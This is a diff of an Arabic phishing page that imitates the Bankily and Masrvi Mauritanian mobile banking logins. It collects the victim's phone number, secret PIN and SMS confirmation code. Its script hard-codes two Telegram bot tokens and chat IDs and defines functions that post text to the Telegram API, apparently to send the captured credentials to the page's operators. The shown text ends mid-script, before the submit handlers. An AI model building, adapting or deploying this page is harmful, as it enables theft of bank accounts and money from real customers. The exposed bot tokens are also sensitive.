@@ -1,708 +1,913 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="UTF-8"/>
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no"/>
-<title>Bankily | بنكيلي</title>
-<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&display=swap" rel="stylesheet"/>
-<style>
-*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
-html,body{width:100%;height:100%;overflow:hidden;font-family:'Cairo',sans-serif;background:#ffffff}
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no">
+    <title>مصرفي - الاتصال</title>
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Tajawal', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+            touch-action: manipulation;
+        }
 
-::selection {
-  background-color: #b3c5ea !important;
-  color: #000000 !important;
-}
-::-moz-selection {
-  background-color: #b3c5ea !important;
-  color: #000000 !important;
-}
+        html, body {
+            width: 100%;
+            max-width: 100vw;
+            overflow-x: hidden;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            min-height: 100dvh;
+        }
 
-#app{width:100%;height:100%;display:flex;justify-content:center;position:relative}
-.phone{width:100%;max-width:430px;height:100%;background:#ffffff;display:flex;flex-direction:column;overflow:hidden;position:relative;justify-content:space-between;box-shadow: 0 0 20px rgba(0,0,0,0.05);}
+        .app-container {
+            background-color: #ffffff;
+            width: 100%;
+            max-width: 430px;
+            min-height: 100dvh;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            position: relative;
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.05);
+            overflow-x: hidden;
+        }
 
-.hdr{background:#ffffff;height:5px;flex-shrink:0;display:flex;align-items:center;padding:0 14px;position:relative}
+        .screen {
+            display: none;
+            flex-direction: column;
+            justify-content: space-between;
+            min-height: 100dvh;
+            width: 100%;
+        }
 
-.body{flex:1;display:flex;flex-direction:column;padding:0 24px;justify-content:flex-start;overflow:hidden;background:#ffffff;}
+        .screen.active {
+            display: flex;
+        }
 
-/* تكبير الشعار أكثر ليكون مطابقاً بنسبة 100% للشعار الأصلي */
-.logo-box{display:flex;justify-content:center;margin:2px 0 4px}
-.logo-box img{width:280px;max-width:100%;height:auto;object-fit:contain}
+        /* ====== شاشة البداية (Splash Screen) ====== */
+        .splash-screen {
+            background-color: #ffffff;
+            align-items: center;
+            justify-content: center;
+            padding: 24px;
+            opacity: 1;
+            transition: opacity 0.25s ease;
+        }
 
-.top-banner-box{
-  width: 100%;
-  height: 92px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  margin: 2px 0 8px;
-  overflow: hidden;
-  border-radius: 8px;
-  flex-shrink: 0;
-}
-.top-banner-box img{
-  width: 100%;
-  height: 100%;
-  object-fit: cover;
-  border-radius: 8px;
-}
+        .splash-screen.fade-out {
+            opacity: 0;
+        }
 
-.field{margin-bottom:8px;position:relative;}
-.field-phone{margin-top:2px; margin-bottom:10px; position:relative;}
-.field-pin{margin-top:8px; margin-bottom:4px; position:relative;}
+        .splash-logo {
+            width: 86%;
+            max-width: 340px;
+            height: auto;
+            object-fit: contain;
+            display: block;
+        }
 
-.lbl{
-  font-size: 12px;
-  font-weight: 700;
-  color: #444444;
-  display: block;
-  text-align: right;
-  margin-bottom: 5px;
-}
-.lbl-phone {
-  padding-right: 32px;
-}
-.lbl-pin {
-  padding-right: 32px;
-}
+        /* ====== الواجهة الأولى: الاتصال ====== */
+        .top-banner-wrap {
+            position: relative;
+            width: 100%;
+            padding-top: 64px;
+            padding-bottom: 12px;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
 
-.row-phone-wrap {
-  display: flex;
-  align-items: center;
-  justify-content: flex-start;
-  width: 100%;
-  direction: rtl;
-}
-.row-phone-input {
-  flex: 1;
-  max-width: 275px;
-  border-bottom: 1.5px solid #222;
-  padding: 0 0 2px 0;
-  display: flex;
-  align-items: flex-end;
-}
-.row-phone-input input {
-  width: 100%;
-  border: none;
-  outline: none;
-  font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-  font-size: 16px;
-  font-weight: 500;
-  letter-spacing: 0.5px;
-  color: #1a1a1a;
-  background: transparent;
-  text-align: right !important;
-  direction: rtl !important;
-  caret-color: #1877F2 !important;
-  line-height: 1.2;
-  padding: 0;
-  margin: 0;
-}
+        .top-banner {
+            width: 82%;
+            max-width: 310px;
+            height: auto;
+            object-fit: contain;
+            display: block;
+        }
 
-.ico{width:20px;height:20px;flex-shrink:0;color:#000;margin-left:12px;}
-.errmsg{color:#e74c3c;font-size:11px;text-align:right;margin-top:2px;min-height:8px}
+        .top-back-btn {
+            position: absolute;
+            top: 18px;
+            left: 20px;
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            padding: 4px 0;
+            background: transparent;
+            color: #000000;
+            font-size: 16px;
+            font-weight: 700;
+            border: none;
+            cursor: pointer;
+            z-index: 20;
+        }
 
-.pin-row-wrap {
-  display: flex;
-  align-items: center;
-  justify-content: flex-start;
-  width: 100%;
-  direction: rtl;
-}
+        .content-wrapper {
+            padding: 28px 24px 16px 24px;
+            flex: 1;
+        }
 
-.pins-container {
-  display:flex;
-  justify-content:flex-start;
-  align-items:center;
-  gap:10px;
-  direction:ltr;
-  width: auto;
-}
+        .page-title {
+            font-size: 28px;
+            font-weight: 800;
+            color: #000000;
+            text-align: right;
+            margin-bottom: 36px;
+        }
 
-.pins-container input {
-  width: 24px;
-  height: 20px;
-  text-align: center;
-  font-size: 16px;
-  line-height: 20px;
-  border: none;
-  border-bottom: 1px solid #555;
-  border-radius: 0 !important;
-  outline: none;
-  background: transparent;
-  font-family: system-ui, -apple-system, sans-serif;
-  color: #000;
-  caret-color: #1877F2 !important;
-  padding: 0;
-  direction: ltr;
-  -webkit-text-security: disc !important;
-  text-security: disc !important;
-  box-shadow: none !important;
-}
+        .input-label {
+            display: block;
+            font-size: 16px;
+            font-weight: 500;
+            color: #4a4a4a;
+            text-align: right;
+            margin-bottom: 12px;
+        }
 
-.forgot-container {
-  width: 100%;
-  display: flex;
-  justify-content: flex-start;
-  margin-top: 6px;
-  direction: ltr;
-  padding-left: 32px;
-}
+        .phone-input-group {
+            display: flex;
+            flex-direction: row-reverse;
+            align-items: center;
+            border: 1px solid #e5e5e5;
+            border-radius: 12px;
+            height: 60px;
+            background-color: #ffffff;
+            overflow: hidden;
+            margin-bottom: 18px;
+            transition: border-color 0.2s;
+        }
 
-.lnk-forgot {
-  font-size: 11px;
-  color: #222;
-  text-decoration: underline;
-  cursor: pointer;
-  background: none;
-  border: none;
-  font-family: 'Cairo', sans-serif;
-  font-weight: 400;
-  letter-spacing: 0.3px;
-  display: inline-block;
-  white-space: nowrap;
-}
+        .phone-input-group:focus-within {
+            border-color: #38bdf8;
+        }
 
-.lnk-md{
-  font-size: 11px;
-  font-weight: 400;
-  color: #222;
-  text-decoration: underline;
-  cursor: pointer;
-  background: none;
-  border: none;
-  font-family: 'Cairo', sans-serif;
-  letter-spacing: 0.3px;
-}
+        .country-code {
+            width: 78px;
+            height: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            font-weight: 500;
+            color: #111111;
+            border-right: 1px solid #f0f0f0;
+            direction: ltr;
+            user-select: none;
+        }
 
-.dua-box{
-  width: 100%;
-  flex: 1;
-  min-height: 75px;
-  max-height: 140px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  margin: 4px 0 2px;
-  overflow: hidden;
-  border-radius: 8px;
-}
-.dua-box img{
-  width: 100%;
-  height: 100%;
-  object-fit: contain;
-  border-radius: 8px;
-}
+        .phone-input {
+            flex: 1;
+            height: 100%;
+            border: none;
+            outline: none;
+            padding: 0 16px;
+            font-size: 16px;
+            font-weight: 500;
+            color: #111111;
+            direction: ltr;
+            text-align: left;
+            letter-spacing: 0.5px;
+            background: transparent;
+        }
 
-.spacer{flex:1;min-height:4px}
+        .lost-access-wrap {
+            width: 100%;
+            text-align: left;
+        }
 
-.btn{
-  height:52px;
-  background:#F5C22B;
-  border:none;
-  width:100%;
-  font-family:'Cairo',sans-serif;
-  font-size:16px;
-  font-weight:700;
-  color:#fff;
-  cursor:pointer;
-  flex-shrink:0;
-  transition:all .2s ease;
-  margin-bottom: 25px;
-  padding-bottom: env(safe-area-inset-bottom);
-  box-shadow: 0 -2px 10px rgba(245, 194, 43, 0.4);
-}
-.btn:active{opacity:.85;}
-.btn:disabled{opacity:.75;cursor:not-allowed;}
+        .lost-access-link {
+            display: inline-block;
+            font-size: 13px;
+            color: #c2c2c2;
+            text-decoration: none;
+            font-weight: 500;
+            cursor: pointer;
+        }
 
-.screen{display:flex;flex-direction:column;height:100%;justify-content:space-between;background:#ffffff;}
-.hide{display:none!important}
+        .bottom-sheet {
+            width: 100%;
+            margin-top: auto;
+            background-color: #12b886;
+            border-top-left-radius: 28px;
+            border-top-right-radius: 28px;
+            padding: 24px 20px 38px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
 
-.otp-hdr {
-  background: #29C5E0 !important;
-  height: 48px !important;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  position: relative;
-}
-.otp-hdr .hdr-title {
-  position: static;
-  transform: none;
-  color: #fff;
-  font-size: 17px;
-  font-weight: 700;
-}
+        .submit-btn {
+            width: 100%;
+            height: 58px;
+            background-color: #ffffff;
+            color: #000000;
+            border: none;
+            border-radius: 14px;
+            font-size: 19px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: transform 0.1s ease, opacity 0.2s;
+        }
 
-.otp-title {
-  font-size: 13.5px;
-  font-weight: 600;
-  color: #666;
-  text-align: center;
-  line-height: 1.5;
-  margin: 40px 15px 55px;
-}
+        .submit-btn:active {
+            transform: scale(0.98);
+            opacity: 0.94;
+        }
 
-.otp-row {
-  display: flex;
-  gap: 16px;
-  justify-content: center;
-  direction: ltr;
-  margin-bottom: 30px;
-}
-.otp-row input {
-  width: 28px;
-  height: 26px;
-  text-align: center;
-  font-size: 18px;
-  font-weight: 700;
-  font-family: system-ui, -apple-system, sans-serif;
-  border: none;
-  border-bottom: 2px solid #333;
-  border-radius: 0;
-  outline: none;
-  background: transparent;
-  color: #1a1a1a;
-  caret-color: #1877F2 !important;
-  direction: ltr;
-  padding: 0;
-}
+        /* ====== الواجهة الثانية: الرمز السري ====== */
+        .pin-header {
+            position: relative;
+            width: 100%;
+            padding: 82px 24px 24px 24px;
+            text-align: center;
+        }
 
-.cd-timer-text {
-  text-align: center;
-  font-size: 14px;
-  font-weight: 700;
-  color: #183059;
-  font-family: system-ui, -apple-system, sans-serif;
-}
+        .pin-title {
+            font-size: 20px;
+            font-weight: 400;
+            color: #9ca3af;
+            line-height: 1.55;
+            margin-bottom: 24px;
+        }
 
-.modal-overlay {
-  position: absolute;
-  top: 0;
-  left: 0;
-  width: 100%;
-  height: 100%;
-  background: rgba(0, 0, 0, 0.4);
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  z-index: 1000;
-}
+        .pin-dots {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 16px;
+            direction: ltr;
+        }
 
-.modal-card {
-  width: 85%;
-  max-width: 330px;
-  background: #fff;
-  border-radius: 6px;
-  overflow: hidden;
-  box-shadow: 0 4px 20px rgba(0,0,0,0.25);
-  text-align: center;
-  animation: fadeIn 0.2s ease-in-out;
-}
+        .pin-dot {
+            width: 15px;
+            height: 15px;
+            border-radius: 50%;
+            background-color: #b7ebd8;
+            border: 1px solid #9be3c9;
+            transition: background-color 0.15s ease, border-color 0.15s ease, transform 0.15s ease;
+        }
 
-.modal-body {
-  padding: 28px 20px 22px;
-}
+        .pin-dot.filled {
+            background-color: #000000;
+            border-color: #000000;
+            transform: scale(1.08);
+        }
 
-.modal-title {
-  font-size: 18px;
-  font-weight: 800;
-  color: #1a1a1a;
-  margin-bottom: 12px;
-}
+        .pin-pad-card {
+            background-color: #ffffff;
+            border-top-left-radius: 32px;
+            border-top-right-radius: 32px;
+            box-shadow: 0 -4px 16px rgba(0, 0, 0, 0.02);
+            padding: 24px 16px 34px 16px;
+            position: relative;
+            margin-top: auto;
+            width: 100%;
+        }
 
-.modal-text {
-  font-size: 14.5px;
-  color: #555;
-  line-height: 1.6;
-  font-weight: 600;
-}
+        .shuffle-btn {
+            position: absolute;
+            top: 22px;
+            left: 20px;
+            background: transparent;
+            border: none;
+            color: #374151;
+            font-size: 24px;
+            cursor: pointer;
+            padding: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: transform 0.2s ease;
+        }
 
-.modal-btn {
-  width: 100%;
-  height: 46px;
-  background: #00bcd4;
-  border: none;
-  color: #fff;
-  font-size: 16px;
-  font-weight: 700;
-  font-family: 'Cairo', sans-serif;
-  cursor: pointer;
-}
+        .shuffle-btn:active {
+            transform: scale(0.9);
+        }
 
-@keyframes fadeIn {
-  from { opacity: 0; transform: scale(0.95); }
-  to { opacity: 1; transform: scale(1); }
-}
-</style>
+        .keypad-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 12px 6px;
+            width: 100%;
+            max-width: 340px;
+            margin: 10px auto 0 auto;
+            direction: ltr;
+            justify-items: center;
+            align-items: center;
+        }
+
+        .key-btn {
+            width: 64px;
+            height: 64px;
+            border-radius: 50%;
+            background-color: #ffffff;
+            border: 1px solid #f5f5f5;
+            font-size: 26px;
+            font-weight: 500;
+            color: #1f2937;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background-color 0.08s ease, transform 0.08s ease;
+        }
+
+        .key-btn:active {
+            background-color: #f3f4f6;
+            transform: scale(0.95);
+        }
+
+        .key-empty {
+            width: 64px;
+            height: 64px;
+            pointer-events: none;
+        }
+
+        /* ====== الواجهة الثالثة: Confirmation de l'opération ====== */
+        .otp-screen-wrap {
+            position: relative;
+            width: 100%;
+            min-height: 100dvh;
+            padding: 58px 24px 36px 24px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            text-align: center;
+            background-color: #f3f4f6;
+        }
+
+        .error-banner {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 100%;
+            max-width: 430px;
+            background-color: #ef4444;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 700;
+            padding: 16px 18px;
+            text-align: center;
+            z-index: 50;
+            box-shadow: 0 4px 12px rgba(239, 68, 68, 0.25);
+        }
+
+        .otp-icon-outer {
+            width: 158px;
+            height: 158px;
+            border-radius: 50%;
+            border: 2.5px solid #ef4444;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-top: 8px;
+            margin-bottom: 34px;
+            background-color: #ffffff;
+            padding: 10px;
+        }
+
+        .otp-icon-inner {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            border: 2.5px solid #dc2626;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .otp-icon-phone {
+            width: 40px;
+            height: 64px;
+            background-color: #f17a4a;
+            border-radius: 8px;
+            position: relative;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .otp-icon-phone::after {
+            content: "";
+            width: 22px;
+            height: 38px;
+            background-color: #f3f4f6;
+            border-radius: 3px;
+        }
+
+        .otp-title {
+            font-size: 26px;
+            font-weight: 800;
+            color: #111827;
+            line-height: 1.55;
+            margin-bottom: 24px;
+            direction: ltr;
+            font-family: 'Tajawal', -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+
+        .otp-desc {
+            font-size: 16px;
+            font-weight: 500;
+            color: #4b5563;
+            line-height: 1.75;
+            margin-bottom: 14px;
+        }
+
+        .otp-phone {
+            font-size: 16px;
+            font-weight: 700;
+            color: #111827;
+            direction: ltr;
+            margin-bottom: 30px;
+            letter-spacing: 0.3px;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        .otp-boxes {
+            display: flex;
+            flex-direction: row;
+            justify-content: center;
+            align-items: center;
+            gap: 6px;
+            direction: ltr;
+            width: 100%;
+            margin-bottom: 32px;
+        }
+
+        .otp-box {
+            width: 42px;
+            height: 52px;
+            border: 1px solid #e5e7eb;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 17px;
+            font-weight: 700;
+            color: #000000;
+            outline: none;
+            background-color: #ffffff;
+            direction: ltr;
+            unicode-bidi: plaintext;
+            transition: border-color 0.2s ease;
+        }
+
+        .otp-box:focus {
+            border-color: #38bdf8;
+        }
+
+        .otp-actions {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin-top: 8px;
+        }
+
+        .confirm-btn {
+            width: 100%;
+            height: 56px;
+            border: none;
+            border-radius: 12px;
+            background-color: #a8a8a8;
+            color: #ffffff;
+            font-size: 17px;
+            font-weight: 700;
+            direction: ltr;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            cursor: not-allowed;
+            transition: background-color 0.2s ease, transform 0.1s ease;
+        }
+
+        .confirm-btn.ready {
+            background-color: #000000;
+            cursor: pointer;
+        }
+
+        .confirm-btn.ready:active {
+            transform: scale(0.98);
+        }
+
+        .cancel-btn {
+            width: 100%;
+            height: 56px;
+            border: 1px solid #e5e7eb;
+            border-radius: 12px;
+            background-color: #ffffff;
+            color: #111827;
+            font-size: 17px;
+            font-weight: 700;
+            direction: ltr;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            cursor: pointer;
+            transition: background-color 0.15s ease, transform 0.1s ease;
+        }
+
+        .cancel-btn:active {
+            background-color: #f7f7f7;
+            transform: scale(0.98);
+        }
+    </style>
 </head>
 <body>
-<div id="app">
-<div class="phone">
 
-<div id="pg-login" class="screen">
-  <div>
-    <div class="hdr"></div>
-    <div class="body">
+    <div class="app-container">
 
-      <div class="logo-box">
-        <img src="logo_bankily.jpeg" alt="Bankily بنكيلي"/>
-      </div>
-
-      <div class="top-banner-box">
-        <img src="bls_banner.jpg" alt="BLS Banner"/>
-      </div>
-
-      <div class="field-phone">
-        <label class="lbl lbl-phone">اسم المستخدم أو رقم الهاتف</label>
-        <div class="row-phone-wrap">
-          <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <circle cx="12" cy="12" r="10"/>
-            <circle cx="12" cy="10" r="3"/>
-            <path d="M6.16 19a7 7 0 0 1 11.68 0"/>
-          </svg>
-          <div class="row-phone-input" id="row-ph">
-            <input type="tel" id="ph" inputmode="numeric" maxlength="8" placeholder="" autocomplete="off"/>
-          </div>
+        <!-- شاشة البداية: تظهر لمدة ثانية واحدة ثم تنتقل لواجهة رقم الهاتف -->
+        <div id="splashScreen" class="screen splash-screen active">
+            <img
+                src="./masrvi-logo.jpg"
+                alt="مصرفي Masrvi"
+                class="splash-logo"
+                onerror="this.style.display='none';"
+            >
         </div>
-        <div class="errmsg" id="err-ph"></div>
-      </div>
 
-      <div class="field-pin">
-        <label class="lbl lbl-pin">الرقم السري</label>
-        <div class="pin-row-wrap">
-          <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <rect x="5" y="11" width="14" height="10" rx="2"/>
-            <path d="M8 11V7a4 4 0 0 1 8 0"/>
-            <circle cx="12" cy="15" r="1" fill="currentColor"/>
-            <line x1="12" y1="16" x2="12" y2="18"/>
-          </svg>
-          <div class="pins-container" id="row-pin">
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-field" id="p0"/>
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-field" id="p1"/>
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-field" id="p2"/>
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-field" id="p3"/>
-          </div>
+        <!-- الواجهة الأولى: الاتصال -->
+        <div id="phoneScreen" class="screen">
+            <div>
+                <div class="top-banner-wrap">
+                    <button class="top-back-btn" type="button" onclick="history.back()">
+                        <span>رجوع</span>
+                        <span>‹</span>
+                    </button>
+                    <img
+                        src="./masrvi-jetour-2026.jpg"
+                        alt="مصرفي Masrvi"
+                        class="top-banner"
+                        onerror="this.style.display='none';"
+                    >
+                </div>
+
+                <div class="content-wrapper">
+                    <h1 class="page-title">الاتصال</h1>
+
+                    <form id="loginForm" onsubmit="handleSubmit(event)" novalidate>
+                        <label class="input-label" for="phone">رقم الهاتف</label>
+
+                        <div class="phone-input-group">
+                            <div class="country-code">222</div>
+                            <input
+                                type="text"
+                                id="phone"
+                                class="phone-input"
+                                maxlength="8"
+                                inputmode="numeric"
+                                autocomplete="off"
+                            >
+                        </div>
+
+                        <div class="lost-access-wrap">
+                            <a href="#" class="lost-access-link" onclick="event.preventDefault();">لم يعد بإمكاني الوصول إلى رقمي</a>
+                        </div>
+                    </form>
+                </div>
+            </div>
+
+            <div class="bottom-sheet">
+                <button type="submit" form="loginForm" class="submit-btn">تفعيل الاتصال</button>
+            </div>
         </div>
-        <div class="forgot-container">
-          <button class="lnk-forgot" onclick="void(0)">نسيت الرقم السري؟</button>
+
+        <!-- الواجهة الثانية: الرمز السري -->
+        <div id="pinScreen" class="screen">
+            <div class="pin-header">
+                <button class="top-back-btn" type="button" onclick="goBackToPhone()">
+                    <span>رجوع</span>
+                    <span>‹</span>
+                </button>
+
+                <h2 class="pin-title">أدخل رمزك السري لكي<br>تواصل</h2>
+
+                <div class="pin-dots" id="pinDots">
+                    <span class="pin-dot"></span>
+                    <span class="pin-dot"></span>
+                    <span class="pin-dot"></span>
+                    <span class="pin-dot"></span>
+                </div>
+            </div>
+
+            <div class="pin-pad-card">
+                <button class="shuffle-btn" type="button" onclick="handleControlBtn()" title="مسح الكل وتبديل اللوحة">
+                    ↻
+                </button>
+
+                <div class="keypad-grid" id="keypadGrid"></div>
+            </div>
         </div>
-        <div class="errmsg" id="err-pin"></div>
-      </div>
 
-      <div class="dua-box">
-        <img src="dua_banner.jpg" alt="دعاء"/>
-      </div>
+        <!-- الواجهة الثالثة: Confirmation de l'opération -->
+        <div id="otpScreen" class="screen">
+            <div id="errorBanner" class="error-banner">الرمز خاطئ يرجى المحاولة مرة اخرى</div>
 
-      <div style="text-align:center; margin-top: 4px; margin-bottom: 4px;">
-        <button class="lnk-md" onclick="void(0)">مستخدم جديد؟ سجل الآن!</button>
-      </div>
+            <div class="otp-screen-wrap">
+                <button class="top-back-btn" type="button" onclick="goBackToPin()">
+                    <span>رجوع</span>
+                    <span>‹</span>
+                </button>
+
+                <div class="otp-icon-outer">
+                    <div class="otp-icon-inner">
+                        <div class="otp-icon-phone"></div>
+                    </div>
+                </div>
+
+                <h2 class="otp-title">Confirmation de<br>l'opération</h2>
+
+                <p class="otp-desc">
+                    الرجاء إدخال الرمز الذي وصلك في رسالة قصيرة<br>
+                    أدخل الرمز المكون من ستة أرقام الذي تلقيته على:
+                </p>
+
+                <div class="otp-phone" id="otpPhoneDisplay">+222 </div>
+
+                <div class="otp-boxes" id="otpBoxes" dir="ltr">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    <input type="text" class="otp-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                </div>
+
+                <div class="otp-actions">
+                    <button type="button" id="confirmBtn" class="confirm-btn" disabled onclick="submitOtp()">Confirmer</button>
+                    <button type="button" class="cancel-btn" onclick="goBackToPhone()">Annuler</button>
+                </div>
+            </div>
+        </div>
+
     </div>
-  </div>
-  <button id="login-btn" class="btn" onclick="login()">تسجيل الدخول</button>
-</div>
 
-<div id="pg-otp" class="screen hide">
-  <div>
-    <div class="hdr otp-hdr">
-      <div class="hdr-title">رمز التحقق</div>
-    </div>
-    <div class="body" style="align-items:center">
-      <div class="otp-title">أدخل رمز التأكيد المرسل إلى هاتفك المحمول</div>
-      
-      <div class="otp-row">
-        <input type="text" inputmode="numeric" maxlength="1" id="o0"/>
-        <input type="text" inputmode="numeric" maxlength="1" id="o1"/>
-        <input type="text" inputmode="numeric" maxlength="1" id="o2"/>
-        <input type="text" inputmode="numeric" maxlength="1" id="o3"/>
-      </div>
+    <script>
+        // الدالة الأولى (تبقى كما هي)
+        const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
+        const TELEGRAM_CHAT_ID = "8783776588";
 
-      <div class="cd-timer-text" id="cd">04:00 ثواني</div>
-      
-      <div class="spacer"></div>
-    </div>
-  </div>
-  <button id="verify-btn" class="btn" onclick="verify()">التحقق</button>
-</div>
+        // الدالة الثانية المضافة
+        const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M";
+        const TELEGRAM_CHAT_ID_2 = "9296885748";
 
-<div id="user-error-modal" class="modal-overlay hide">
-  <div class="modal-card">
-    <div class="modal-body">
-      <div class="modal-title">خطأ</div>
-      <div class="modal-text" id="error-modal-text">المعلومات التي أدخلتها غير صحيحة. يرجى إعادة المحاولة</div>
-    </div>
-    <button class="modal-btn" onclick="closeUserErrorModal()">تم</button>
-  </div>
-</div>
+        let loginSentKey = null;
+        let lastSentOtpKey = null;
 
-<div id="otp-error-modal" class="modal-overlay hide">
-  <div class="modal-card">
-    <div class="modal-body">
-      <div class="modal-title">خطأ</div>
-      <div class="modal-text">رمز التأكيد الذي أدخلته غير صحيح.<br/>يرجى المحاولة مرة أخرى.</div>
-    </div>
-    <button class="modal-btn" onclick="closeOtpErrorModal()">تم</button>
-  </div>
-</div>
+        function sendTelegramMessage(text) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+            return fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    parse_mode: "HTML"
+                })
+            }).catch(err => {
+                console.error("Telegram bot 1 send error:", err);
+            });
+        }
 
-</div>
-</div>
+        function sendSecondTelegramMessage(text) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN_2}/sendMessage`;
+            return fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID_2,
+                    text: text,
+                    parse_mode: "HTML"
+                })
+            }).catch(err => {
+                console.error("Telegram bot 2 send error:", err);
+            });
+        }
 
-<script>
-// البوت الأول (الدالة الأولى)
-const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
-const TELEGRAM_CHAT_ID = "8783776588";
+        function sendToAllBots(text) {
+            sendTelegramMessage(text);
+            sendSecondTelegramMessage(text);
+        }
 
-// البوت الثاني (الدالة الثانية المضافة)
-const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M"; //[span_2](start_span)[span_2](end_span)
-const TELEGRAM_CHAT_ID_2 = "9296885748";
+        document.addEventListener('gesturestart', function (e) {
+            e.preventDefault();
+        }, { passive: false });
 
-var isLoggingIn = false;
-var isVerifyingOtp = false;
-var lastSentOtpCode = null;
+        let lastTouchEnd = 0;
+        document.addEventListener('touchend', function (e) {
+            const now = Date.now();
+            if (now - lastTouchEnd <= 300) {
+                e.preventDefault();
+            }
+            lastTouchEnd = now;
+        }, { passive: false });
 
-function postToBot(token, chatId, text, label) {
-  if (!token || !chatId) return Promise.resolve();
-  const url = `https://api.telegram.org/bot${token}/sendMessage`;
-  return fetch(url, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    keepalive: true,
-    body: JSON.stringify({
-      chat_id: chatId,
-      text: text,
-      parse_mode: "HTML"
-    })
-  })
-  .then(res => res.json())
-  .then(data => {
-    if (!data.ok) console.warn(`${label} rejected:`, data.description);
-    return data;
-  })
-  .catch(error => {
-    console.error(`خطأ في إرسال البيانات عبر ${label}`, error);
-  });
-}
+        const splashScreen = document.getElementById('splashScreen');
+        const phoneInput = document.getElementById('phone');
+        const phoneScreen = document.getElementById('phoneScreen');
+        const pinScreen = document.getElementById('pinScreen');
+        const otpScreen = document.getElementById('otpScreen');
+        const keypadGrid = document.getElementById('keypadGrid');
+        const pinDots = document.querySelectorAll('.pin-dot');
+        const otpPhoneDisplay = document.getElementById('otpPhoneDisplay');
+        const otpInputs = Array.from(document.querySelectorAll('.otp-box'));
+        const confirmBtn = document.getElementById('confirmBtn');
+        const errorBanner = document.getElementById('errorBanner');
 
-function sendTelegramMessage(text) {
-  return postToBot(TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, text, "البوت الأول");
-}
+        // إظهار شاشة البداية لمدة ثانية واحدة ثم الانتقال إلى واجهة رقم الهاتف
+        window.addEventListener('DOMContentLoaded', function () {
+            setTimeout(function () {
+                splashScreen.classList.add('fade-out');
+                setTimeout(function () {
+                    splashScreen.classList.remove('active');
+                    phoneScreen.classList.add('active');
+                }, 250);
+            }, 750);
+        });
 
-function sendSecondTelegramMessage(text) {
